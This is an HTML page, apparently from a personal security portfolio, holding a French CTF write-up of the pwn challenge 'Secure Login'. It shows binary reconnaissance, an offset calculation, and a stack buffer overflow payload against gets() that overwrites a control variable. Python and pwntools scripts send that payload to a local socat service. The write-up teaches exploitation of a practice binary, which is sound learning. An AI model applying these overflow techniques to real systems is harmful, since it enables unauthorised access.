@@ -1,0 +1,202 @@
+<!doctype html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Secure Login — 0dyss3y</title>
+<meta name="description" content="Writeup CTF Pwn : stack buffer overflow sur une variable de contrôle, binaire non protégé, service réseau via socat et décodage base32/base64, par 0dyss3y (Shadowalker).">
+<link rel="canonical" href="https://einstein306.github.io/0dyss3y-site/writeups/ctf/secure-login.html">
+<link rel="alternate" hreflang="fr" href="https://einstein306.github.io/0dyss3y-site/writeups/ctf/secure-login.html">
+<link rel="alternate" hreflang="en" href="https://einstein306.github.io/0dyss3y-site/en/writeups/ctf/secure-login.html">
+<link rel="alternate" hreflang="x-default" href="https://einstein306.github.io/0dyss3y-site/writeups/ctf/secure-login.html">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Secure Login — 0dyss3y">
+<meta property="og:description" content="Pwn : stack buffer overflow sur une variable de contrôle, binaire non protégé.">
+<meta property="og:url" content="https://einstein306.github.io/0dyss3y-site/writeups/ctf/secure-login.html">
+<meta property="og:image" content="../../assets/img/og-image.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" type="image/svg+xml" href="../../assets/img/favicon.svg">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../../assets/css/tokens.css">
+<link rel="stylesheet" href="../../assets/css/base.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+</head>
+<body>
+<a class="skip-link" href="#contenu">Aller au contenu</a>
+<div class="reading-progress" aria-hidden="true"></div>
+<div class="mobile-header">
+  <a href="../../index.html" class="identity-handle mono">0dyss3y</a>
+  <div style="display:flex; gap:.5rem;">
+    <button class="icon-btn" type="button" data-theme-toggle aria-pressed="false" aria-label="Changer de thème">◐</button>
+    <button class="hamburger" type="button" data-menu-toggle aria-expanded="false" aria-controls="sidebar" aria-label="Ouvrir le menu"><span></span><span></span><span></span></button>
+  </div>
+</div>
+<div class="layout">
+  <aside class="sidebar" id="sidebar">
+    <div class="identity">
+      <div class="identity-initials" aria-hidden="true">JK</div>
+      <div class="identity-handle mono">0dyss3y</div>
+      <div class="identity-name">Joël Ekoué Kouvahe</div>
+      <div class="identity-title">Pentester AD &amp; réseau · Analyste SOC · Formateur en cybersécurité</div>
+    </div>
+    <div class="identity-links">
+      <a href="https://github.com/Einstein306" target="_blank" rel="noopener">↗ GitHub</a>
+      <a href="https://www.linkedin.com/in/joël-ekoue-kouvahe-562a71261" target="_blank" rel="noopener">↗ LinkedIn</a>
+      <a href="mailto:kouvahejoel4@gmail.com">✉ kouvahejoel4@gmail.com</a>
+    </div>
+    <div class="tag-row" aria-label="Domaines couverts">
+      <span class="tag" data-type="infra">AD</span><span class="tag" data-type="offensif">PENTEST</span>
+      <span class="tag" data-type="defensif">SIEM</span><span class="tag" data-type="infra">NETWORK</span>
+      <span class="tag" data-type="offensif">WEB</span><span class="tag" data-type="infra">CTF</span>
+    </div>
+    <nav class="main-nav" aria-label="Navigation principale">
+      <a href="../../index.html">Accueil</a>
+      <a href="../../projets.html">Projets</a>
+      <a href="../../writeups.html" aria-current="page">Writeups</a>
+      <a href="../../parcours.html">Parcours</a>
+      <a href="../../certifications.html">Certifications</a>
+      <a href="../../a-propos.html">À propos</a>
+    </nav>
+    <a class="btn btn-block" href="#" aria-disabled="true" title="CV bientôt disponible">↓ Télécharger mon CV</a>
+    <div class="sidebar-foot">
+      <div class="lang-switch" role="group" aria-label="Langue">
+        <a class="icon-btn is-active" href="secure-login.html" data-lang-link="fr" aria-current="true">FR</a>
+        <a class="icon-btn" href="../../en/writeups/ctf/secure-login.html" data-lang-link="en">EN</a>
+      </div>
+    </div>
+  </aside>
+
+  <main class="content" id="contenu">
+    <div class="container">
+      <nav class="breadcrumb" aria-label="Fil d'Ariane"><a href="../../writeups.html#ctf">Writeups</a> / CTF / Secure Login</nav>
+      <header>
+        <div class="card-meta">
+          <span class="tag" data-type="offensif">PWN</span>
+          <span>Easy</span><span>·</span><span>Auteur : Shadowalker</span>
+        </div>
+        <h1>Secure Login</h1>
+        <p class="lede">Un écran de connexion « Secure Login » planque une variable de contrôle juste après un buffer non borné lu avec <code>gets()</code> — un débordement de pile classique, sans canari ni PIE, qui ouvre directement l'accès à la fonction qui lit le flag.</p>
+      </header>
+
+      <h2>Contexte &amp; énoncé</h2>
+      <p>Le challenge fournit un binaire <code>vuln</code> à exploiter d'abord en local, puis contre un service réseau exposé en <code>nc HOST PORT</code>. Le programme affiche une bannière <code>=== Secure Login v1.0 ===</code>, demande un <code>Username:</code>, puis affiche soit <code>[+] Access granted.</code> suivi du flag (encodé), soit <code>[-] Access denied.</code>.</p>
+
+      <h2>Reconnaissance du binaire</h2>
+      <pre><code>$ file vuln
+vuln: ELF 64-bit LSB executable, x86-64, version 1 (SYSV), dynamically linked, ...</code></pre>
+      <p>Binaire dynamique et non strippé : les symboles comme <code>main</code> et <code>win</code> restent visibles. Vérification des protections à la main avec <code>readelf</code> (pas de <code>checksec</code> disponible sur la machine) :</p>
+      <pre><code>$ readelf -l vuln | grep -A1 GNU_STACK
+GNU_STACK  ...  RW   0x10          # pas de E -> pile non exécutable (NX actif)
+
+$ readelf -h vuln | grep Type
+Type: EXEC (Executable file)       # EXEC et non DYN -> pas de PIE, adresses fixes
+
+$ readelf -s vuln | grep -i stack_chk
+(rien)                              # pas de __stack_chk_fail -> pas de canari de pile</code></pre>
+      <p>Absence de canari = condition nécessaire pour qu'un simple débordement de variable de contrôle fonctionne sans déclencher de détection. Recherche de chaînes utiles :</p>
+      <pre><code>$ strings vuln | grep -iE "login|flag|granted|denied"
+flag.txt
+[!] flag.txt not found on this host.
+=== Secure Login v1.0 ===
+Username:
+[+] Access granted.
+[-] Access denied.</code></pre>
+      <p><code>strings</code> ne révèle aucun flag, même encodé : seulement des messages fonctionnels et le nom d'un fichier externe (<code>flag.txt</code>) qui n'existe que côté serveur. La seule voie est l'exploitation réelle.</p>
+
+      <h2>Démarche</h2>
+      <h3>Désassemblage et calcul de l'offset</h3>
+      <pre><code>$ objdump -d -M intel --disassemble=main vuln</code></pre>
+      <pre><code>40128f:  c7 45 fc 00 00 00 00   mov  DWORD PTR [rbp-0x4], 0x0      ; access_level = 0
+...
+4012d7:  48 8d 45 d0            lea  rax, [rbp-0x30]               ; &amp;name
+4012db:  48 89 c7               mov  rdi, rax
+4012e3:  e8 f8 fd ff ff         call gets@plt                       ; gets(name)
+4012e8:  81 7d fc 37 13 00 00   cmp  DWORD PTR [rbp-0x4], 0x1337    ; if (access_level == 0x1337)
+4012ef:  75 16                  jne  401307                         ; sinon -> "Access denied"
+...
+401300:  e8 f1 fe ff ff         call win                            ; win()</code></pre>
+      <p>Le buffer <code>name</code> est à <code>rbp-0x30</code>, la variable de contrôle <code>access_level</code> à <code>rbp-0x4</code>. Offset exploitable : <code>0x30 - 0x4 = 0x2c = 44</code> octets à écrire avant d'atteindre le premier octet de <code>access_level</code>, puis la valeur attendue <code>0x1337</code>.</p>
+      <p>Méthode alternative, indépendante du désassemblage et plus robuste sur un binaire strippé ou une fonction plus complexe — le motif cyclique :</p>
+      <pre><code>$ python3 -c "from pwn import cyclic; print(cyclic(64).decode())"
+$ python3 -c "from pwn import cyclic_find; print(cyclic_find(0x61616167))"</code></pre>
+      <p>Les deux méthodes convergent vers <strong>44</strong>. Vérification sous <code>gdb</code> avant d'envoyer en aveugle contre le service distant :</p>
+      <pre><code>$ gdb ./vuln
+(gdb) break *main+101      # juste avant le "cmp" sur access_level
+(gdb) run
+Username: AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\x37\x13\x00\x00
+(gdb) x/xw $rbp-0x4</code></pre>
+      <p><strong>Piège rencontré en pratique :</strong> taper un commentaire (<code>#  entrer un motif cyclique</code>) directement dans <code>gdb</code> alors que le programme attendait une entrée sur <code>Username:</code> a envoyé ce texte littéral au programme et non à <code>gdb</code> — dans un terminal interactif, il n'existe pas de « commentaire » : tout ce qui est tapé va au processus qui a le focus sur <code>stdin</code>.</p>
+
+      <h3>Construction du payload et piège little-endian</h3>
+      <pre><code>payload = b"A" * 44 + b"\x37\x13\x00\x00"</code></pre>
+      <p><code>b"A" * 44</code> remplit le buffer <code>name</code> (32 octets) et continue de 12 octets supplémentaires dus à l'alignement choisi par le compilateur, jusqu'à la limite de <code>access_level</code>. <code>b"\x37\x13\x00\x00"</code> encode <code>0x1337</code> en 4 octets little-endian. <strong>Erreur classique à éviter</strong> : écrire <code>b"\x00\x00\x13\x37"</code> (ordre « naturel » de lecture) comparerait en réalité <code>0x37130000</code>, qui n'est pas <code>0x1337</code> — l'exploit échouerait silencieusement.</p>
+
+      <h3>Test en local avant l'attaque réseau</h3>
+      <pre><code>$ python3 -c "
+payload = b'A'*44 + b'\x37\x13\x00\x00'
+open('payload.bin','wb').write(payload)
+"
+$ ./vuln < payload.bin</code></pre>
+      <pre><code>=== Secure Login v1.0 ===
+Username: [+] Access granted.
+[!] flag.txt not found on this host.</code></pre>
+      <p><code>Access granted</code> confirme que l'offset et la valeur sont corrects. Le message <code>flag.txt not found</code> est attendu : ce fichier n'existe que sur l'instance serveur.</p>
+
+      <h3>Mise en place du service réseau et pièges d'infrastructure</h3>
+      <p>Première tentative avec <code>socat</code>, en allouant un pseudo-terminal :</p>
+      <pre><code>$ socat TCP-LISTEN:1337,reuseaddr,fork EXEC:./vuln,pty,stderr,echo=0</code></pre>
+      <p><strong>Résultat observé</strong> : la connexion se bloquait après l'envoi du payload, sans jamais recevoir la réponse. L'option <code>pty</code> introduit une couche de traitement supplémentaire (mode canonique, échos) qui interfère avec un payload binaire brut contenant des octets non imprimables (<code>\x00\x00</code>).</p>
+      <p>Correction — suppression de <code>pty</code>, inutile pour un programme <code>stdin</code>/<code>stdout</code> simple :</p>
+      <pre><code>$ socat TCP-LISTEN:1337,reuseaddr,fork EXEC:./vuln</code></pre>
+      <p><strong>Deuxième piège</strong> : port déjà utilisé après un <code>Ctrl+C</code> incomplet sur une instance précédente (qui avait forké) :</p>
+      <pre><code>socat[799881] E bind(5, {AF=2 0.0.0.0:1337}, 16): Address already in use
+
+$ sudo ss -tlnp | grep 1337
+$ sudo pkill -9 socat</code></pre>
+      <p>« Le service ne répond pas comme prévu » ne signifie pas toujours que l'exploit est faux — ici, l'ancienne instance mal configurée interceptait encore les connexions.</p>
+
+      <h3>Exploitation à distance</h3>
+      <pre><code>import socket, time
+
+s = socket.create_connection(('127.0.0.1', 1337))
+time.sleep(0.2)
+print(s.recv(4096).decode())
+
+payload = b"A"*44 + b"\x37\x13\x00\x00" + b"\n"
+s.sendall(payload)
+time.sleep(0.3)
+print(s.recv(4096).decode())
+s.close()</code></pre>
+      <p>Le <code>\n</code> final est indispensable : <code>gets()</code> lit jusqu'à un caractère de fin de ligne (ou EOF). Version professionnelle avec <code>pwntools</code>, qui gère le timing et les erreurs de connexion :</p>
+      <pre><code>from pwn import *
+
+io = remote('127.0.0.1', 1337)
+io.sendlineafter(b"Username: ", b"A"*44 + b"\x37\x13\x00\x00")
+print(io.recvall(timeout=2).decode())</code></pre>
+      <pre><code>=== Secure Login v1.0 ===
+Username: [+] Access granted.
+S1ZSV0MzMzNNVlFYRzZLN09OMkdDWTNMTDVYWE1aTFNNWldHNjUzNQ==</code></pre>
+
+      <h2>Solution</h2>
+      <p>La chaîne récupérée n'est pas le flag lui-même mais un encodage à deux niveaux (base32 puis base64). On inverse dans l'ordre inverse de l'encodage :</p>
+      <pre><code>$ echo "S1ZSV0MzMzNNVlFYRzZLN09OMkdDWTNMTDVYWE1aTFNNWldHNjUzNQ==" | base64 -d | base32 -d</code></pre>
+      <p>Ce n'est pas de la cryptographie : base32/base64 sont des encodages réversibles sans clé, destinés uniquement à empêcher une lecture triviale par <code>strings</code>/<code>grep</code>, pas à résister à une analyse volontaire.</p>
+      <p class="flag-masked">Flag : Ucao{••••••••••••••••••}</p>
+
+      <h2>Ce que j'en retiens</h2>
+      <p>La majorité du temps de résolution, même sur un challenge « Easy », passe souvent sur l'infrastructure (socat, PTY, port déjà lié) plutôt que sur la vulnérabilité elle-même. Toujours valider un exploit en local avant de l'envoyer contre un service réseau, pour isoler les problèmes de logique de ceux d'infrastructure. Et ne jamais deviner l'agencement des variables locales sur la pile — toujours le vérifier par désassemblage ou motif cyclique.</p>
+
+      <h2>Outils utilisés</h2>
+      <p><code>file</code>, <code>readelf</code>, <code>objdump</code>, <code>strings</code>, <code>gdb</code>, <code>socat</code>, Python/<code>pwntools</code> (<code>cyclic</code>, <code>cyclic_find</code>, <code>remote</code>), <code>base32</code>/<code>base64</code>.</p>
+
+      <p class="signoff">C'était Shadowalker…</p>
+    </div>
+    <footer class="site-footer"><div class="container"><nav class="footer-nav" aria-label="Navigation secondaire"><a href="../../articles.html">Articles</a></nav>
+      <p>© 2026 Joël Ekoué Kouvahe (0dyss3y).</p></div></footer>
+  </main>
+</div>
+<script src="../../assets/js/main.js"></script>
+</body>
+</html>
